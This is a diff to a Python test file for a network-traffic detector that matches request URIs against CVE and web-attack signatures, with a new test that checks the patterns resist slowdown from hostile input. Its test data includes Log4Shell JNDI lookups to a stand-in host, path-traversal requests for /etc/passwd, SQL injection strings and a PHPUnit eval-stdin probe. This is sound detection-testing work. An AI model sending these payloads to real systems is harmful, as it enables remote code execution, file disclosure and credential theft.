@@ -337,8 +337,17 @@ def _seed_run(tmp_path, monkeypatch, artifacts):
     ("/?q=${jndi:ldap://evil.example/a}", {"CVE-2021-44228"}),
     ("/?q=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D", {"CVE-2021-44228"}),
     ("/?q=%2524%257Bjndi%253Aldap%253A%252F%252Fevil.example%252Fa%257D", {"CVE-2021-44228"}),
-    ("/cgi-bin/.%2e/.%2e/etc/passwd", {"CVE-2021-41773"}),
+    ("/cgi-bin/.%2e/.%2e/etc/passwd", {"CVE-2021-41773", "WEB-TRAVERSAL"}),
     ("/search?q=jndi+is+a+java+api&x=%E2%9C%93", set()),
+    ("/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", {"CVE-2017-9841"}),
+    ("/vendor/phpunit/readme.md", set()),
+    ("/item?id=1%20UNION%20SELECT%20username,password%20FROM%20users", {"WEB-SQLI"}),
+    ("/item?id=1+union+all+select+null,null--", {"WEB-SQLI"}),
+    ("/item?id=1%27%20OR%20%271%27%3D%271", {"WEB-SQLI"}),
+    ("/blog?q=how+a+union+of+two+sets+is+select+ed", set()),
+    ("/download?f=../../../../etc/passwd", {"WEB-TRAVERSAL"}),
+    ("/download?f=..%2f..%2f..%2fwindows/win.ini", {"WEB-TRAVERSAL"}),
+    ("/docs/../images/logo.png", set()),
 ])
 def test_exploit_signatures_are_found_in_url_encoded_requests_too(tmp_path, monkeypatch, uri, expected):
     ev_id, run_id = _seed_run(tmp_path, monkeypatch, [
@@ -347,6 +356,17 @@ def test_exploit_signatures_are_found_in_url_encoded_requests_too(tmp_path, monk
     with get_sync_session() as session:
         found = set(session.execute(select(PcapCveMatches.cve_id).where(PcapCveMatches.run_id == run_id)).scalars())
     assert found == expected
+
+
+def test_no_signature_can_be_made_slow_by_a_hostile_request():
+    import time
+
+    hostile = ["../" * 30_000, "union " + "/*" * 20_000, "'" + " " * 50_000 + "or", "${" * 30_000, "/phpunit/" + "a/" * 50_000, "a" * 200_000]
+    for signature in detections.CVE_SIGNATURES:
+        for text in hostile:
+            started = time.perf_counter()
+            signature["pattern"].search(text)
+            assert time.perf_counter() - started < 0.5, (signature["cve_id"], text[:12])
 
 
 @pytest.mark.parametrize("name, listed", [
